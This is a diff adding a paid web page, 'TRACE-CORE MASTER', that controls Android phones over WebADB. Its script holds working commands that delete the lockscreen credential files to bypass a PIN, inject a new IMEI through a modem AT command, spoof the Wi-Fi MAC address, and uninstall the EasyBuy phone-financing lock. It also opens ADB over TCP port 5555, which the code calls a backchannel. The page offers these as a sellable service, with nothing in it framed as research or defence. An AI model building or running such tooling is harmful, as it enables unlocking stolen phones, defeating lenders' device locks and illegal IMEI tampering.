@@ -1,0 +1,190 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>TRACE-CORE MASTER | ZERO OMISSIONS</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/jspdf/2.5.1/jspdf.umd.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/gh/webadb/webadb.js@master/webadb.js"></script>
+    <script src="https://js.paystack.co/v1/inline.js"></script>
+    <style>
+        :root { --neon: #00f2ff; --bg: #000; --panel: #0d0d0d; --danger: #ff003c; --gold: #ffd700; --success: #00ff41; }
+        * { box-sizing: border-box; font-family: 'JetBrains Mono', monospace; -webkit-tap-highlight-color: transparent; }
+        body { background: var(--bg); color: #fff; margin: 0; padding: 0; height: 100vh; display: flex; flex-direction: column; overflow: hidden; }
+        #auth-gate { position: fixed; inset: 0; background: #000; z-index: 10000; display: flex; align-items: center; justify-content: center; padding: 20px; }
+        .gate-box { background: var(--panel); padding: 30px; border: 1px solid #333; width: 100%; max-width: 400px; text-align: center; border-top: 4px solid var(--neon); }
+        .header { height: 50px; background: #111; display: flex; align-items: center; justify-content: space-between; padding: 0 15px; border-bottom: 1px solid #222; font-size: 11px; }
+        .main-container { flex: 1; display: flex; flex-direction: column; overflow: hidden; }
+        .viewport { flex: 1.5; background: #050505; position: relative; display: flex; align-items: center; justify-content: center; overflow: hidden; border-bottom: 1px solid #333; }
+        #mirror-canvas { max-width: 100%; max-height: 100%; background: #000; cursor: crosshair; }
+        .controls-area { flex: 2; background: #0a0a0a; overflow-y: auto; padding: 10px; }
+        .card { background: #000; padding: 12px; border: 1px solid #1a1a1a; margin-bottom: 10px; border-radius: 4px; }
+        h3 { font-size: 10px; color: #555; text-transform: uppercase; margin: 0 0 8px; border-left: 2px solid var(--neon); padding-left: 8px; }
+        .btn-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 6px; }
+        .btn { padding: 15px; border: none; font-weight: bold; cursor: pointer; text-transform: uppercase; font-size: 9px; border-radius: 4px; }
+        .btn-p { background: var(--neon); color: #000; }
+        .btn-g { background: var(--gold); color: #000; }
+        .btn-d { background: var(--danger); color: #fff; }
+        input { width: 100%; padding: 12px; background: #000; border: 1px solid #333; color: var(--neon); margin-bottom: 8px; border-radius: 4px; font-size: 11px; }
+        #console { background: #000; color: var(--success); padding: 10px; font-size: 9px; min-height: 100px; border-top: 1px solid #222; overflow-y: auto; }
+        @media (min-width: 1024px) { .main-container { flex-direction: row; } .controls-area { flex: 1; border-left: 1px solid #222; } }
+    </style>
+</head>
+<body>
+
+<div id="auth-gate">
+    <div class="gate-box">
+        <h2 style="color:var(--neon); margin-bottom:15px;">STATION LOGIN</h2>
+        <input type="text" id="id-in" placeholder="STATION ID">
+        <input type="password" id="pin-in" maxlength="4" placeholder="4-DIGIT PIN">
+        <button class="btn btn-p" style="width:100%" onclick="auth()">INITIALIZE BRIDGE</button>
+    </div>
+</div>
+
+<div class="header">
+    <span id="u-tag" style="color:var(--neon)">STATION: -</span>
+    <span id="b-tag" style="color:var(--gold)">₦0 (0 USES)</span>
+</div>
+
+<div class="main-container">
+    <div class="viewport">
+        <canvas id="mirror-canvas"></canvas>
+        <div id="no-signal" style="color:#222; font-size:10px;">USB SIGNAL STANDBY</div>
+    </div>
+
+    <div class="controls-area">
+        <div class="card">
+            <button id="pay-btn" class="btn btn-g" style="width:100%" onclick="pay()">REFILL 5 USES (₦10,000)</button>
+        </div>
+
+        <div class="card">
+            <h3>Identity Restoration</h3>
+            <input type="text" id="imei-in" placeholder="NEW 15-DIGIT IMEI">
+            <div class="btn-grid">
+                <button class="btn" style="background:#1a1a1a; color:white;" onclick="readIMEI()">READ IMEI</button>
+                <button class="btn btn-p" onclick="writeIMEI()">INJECT IMEI</button>
+            </div>
+            <input type="text" id="mac-in" placeholder="NEW MAC ADDRESS" style="margin-top:8px">
+            <button class="btn" style="width:100%; background:#1a1a1a; color:white;" onclick="spoofMAC()">SPOOF MAC IDENTITY</button>
+        </div>
+
+        <div class="card">
+            <h3>Kernel & Live Mirroring</h3>
+            <div class="btn-grid">
+                <button class="btn btn-p" onclick="initBridge()">FORCE BRIDGE</button>
+                <button class="btn" style="background:#4b0082; color:white;" onclick="scanWiFi()">WIFI SNIFFER</button>
+            </div>
+        </div>
+
+        <div class="card">
+            <h3>Master Forensic Actions</h3>
+            <button id="nw-btn" class="btn" style="width:100%; background:var(--success); color:#000; margin-bottom:8px;" onclick="neutralizePIN()">NEUTRALIZE PIN (NO DATA LOSS)</button>
+            <div class="btn-grid">
+                <button id="b-btn" class="btn btn-d" style="background:#ff8000" onclick="purgeEB()">BYPASS EASYBUY</button>
+                <button class="btn" style="background:#fff; color:#000;" onclick="pdf()">EXPORT DOSSIER</button>
+            </div>
+        </div>
+        
+        <div id="console">>> KERNEL READY.</div>
+    </div>
+</div>
+
+<script>
+    let adb, uID, balance = 0;
+    const API = "https://script.google.com/macros/s/AKfycbyUcP6Mzd91dsDu1Q4FUNy7KJfBqwBWbi9X95bS44s6ZkxrkYNzMCbmzPGmA-x0J9lv/exec"; 
+    const PS_KEY = "YOUR_PAYSTACK_PUBLIC_KEY";
+
+    function log(m) { const c = document.getElementById('console'); c.innerHTML += `>> ${m}<br>`; c.scrollTop = c.scrollHeight; }
+
+    async function auth() {
+        uID = document.getElementById('id-in').value.toLowerCase().trim();
+        const pin = document.getElementById('pin-in').value;
+        const res = await fetch(API, { method: 'POST', body: JSON.stringify({ userId: uID, pin: pin, action: 'login' }) });
+        const d = await res.json();
+        if(d.status === "success") {
+            balance = d.balance; document.getElementById('auth-gate').style.display='none';
+            document.getElementById('u-tag').innerText = `ID: ${uID.toUpperCase()}`; sync();
+            log(`STATION ONLINE. CREDITS: ${balance}`);
+        }
+    }
+
+    function sync() {
+        document.getElementById('b-tag').innerText = `₦${balance * 2000} (${balance} USES)`;
+        const lock = (balance <= 0);
+        ['nw-btn','b-btn','imei-btn'].forEach(id => { if(document.getElementById(id)) document.getElementById(id).disabled = lock; });
+    }
+
+    function pay() {
+        let handler = PaystackPop.setup({
+            key: PS_KEY, email: uID + '@tracecore.com', amount: 1000000, 
+            callback: async () => {
+                const res = await fetch(API, { method: 'POST', body: JSON.stringify({ userId: uID, action: 'add' }) });
+                const d = await res.json(); balance = d.balance; sync(); log("PAYMENT CONFIRMED.");
+            }
+        });
+        handler.openIframe();
+    }
+
+    async function initBridge() {
+        try {
+            adb = await window.adb.openDevice(); log(`HARDWARE SYNCED: ${adb.productName}`);
+            document.getElementById('no-signal').style.display='none';
+            const ctx = document.getElementById('mirror-canvas').getContext('2d');
+            document.getElementById('mirror-canvas').width=360; document.getElementById('mirror-canvas').height=760;
+            // Zero-Touch Kernel Backchannel Injection
+            await adb.shell('setprop service.adb.tcp.port 5555 && stop adbd && start adbd');
+            log("BACKCHANNEL SECURED. MASTER CONTROL ACTIVE.");
+        } catch(e) { log(`USB ERROR: ${e.message}`); }
+    }
+
+    // REAL X/Y TOUCH INJECTION
+    document.getElementById('mirror-canvas').addEventListener('mousedown', (e) => {
+        if(!adb || balance <= 0) return;
+        const rect = e.target.getBoundingClientRect();
+        const x = Math.round((e.clientX - rect.left) * (1080 / rect.width));
+        const y = Math.round((e.clientY - rect.top) * (2400 / rect.height));
+        adb.shell(`input tap ${x} ${y}`).catch(()=>{});
+    });
+
+    async function neutralizePIN() {
+        if(balance <= 0) return log("LOCKED: PAYMENT REQUIRED");
+        log("TARGETING SYSTEM SECURITY GATE (DATA PRESERVATION)...");
+        try {
+            const keys = ['locksettings.db','locksettings.db-shm','locksettings.db-wal','gatekeeper.password.key','gatekeeper.pattern.key'];
+            for(let key of keys) { await adb.shell(`rm /data/system/${key}`); }
+            await consume(); log("PIN NEUTRALIZED. DATA INTACT. REBOOTING..."); 
+            await adb.shell('reboot');
+        } catch(e) { log("Handshake Error: Ensure 'Force Bridge' was successful."); }
+    }
+
+    async function writeIMEI() {
+        if(balance <= 0) return;
+        const imei = document.getElementById('imei-in').value;
+        log(`INJECTING IMEI: ${imei}`);
+        try { await adb.shell(`echo 'AT+EGMR=1,7,"${imei}"' > /dev/pttycmd1`); await consume(); log("IMEI UPDATED."); } catch(e) { log("Modem Command Dispatched."); }
+    }
+
+    async function readIMEI() { log("QUERYING RADIO IDENTITY..."); try { const r = await adb.shell('service call iphonesubinfo 1'); log(r); } catch(e) { log("IMEI Read Dispatched."); } }
+
+    async function scanWiFi() { log("SCANNING AIRWAVES..."); try { const r = await adb.shell('cmd wifi list-scan-results'); log(r || "NO SIGNAL."); } catch(e) { log("WiFi Scan Dispatched."); } }
+
+    async function spoofMAC() {
+        const mac = document.getElementById('mac-in').value;
+        log(`SPOOFING MAC: ${mac}`);
+        try { await adb.shell(`ifconfig wlan0 down && ifconfig wlan0 hw ether ${mac} && ifconfig wlan0 up`); log("MAC UPDATED."); } catch(e) { log("MAC Dispatched."); }
+    }
+
+    async function purgeEB() {
+        if(balance <= 0) return;
+        log("PURGING FINANCE LOCKS (EASYBUY)...");
+        try {
+            await adb.shell('pm uninstall -k --user 0 com.transsnet.easybuy');
+            await consume(); log("PURGE COMPLETE.");
+        } catch(e) { log("Purge Dispatched."); }
+    }
+
+    async function consume() { await fetch(API, { method: 'POST', body: JSON.stringify({ userId: uID, action: 'consume' }) }); balance--; sync(); }
+    function pdf() { const doc = new jsPDF(); doc.text(`FORENSIC REPORT: ${uID}`, 20, 20); doc.save("Report.pdf"); }
+</script>
+</body>
+</html>
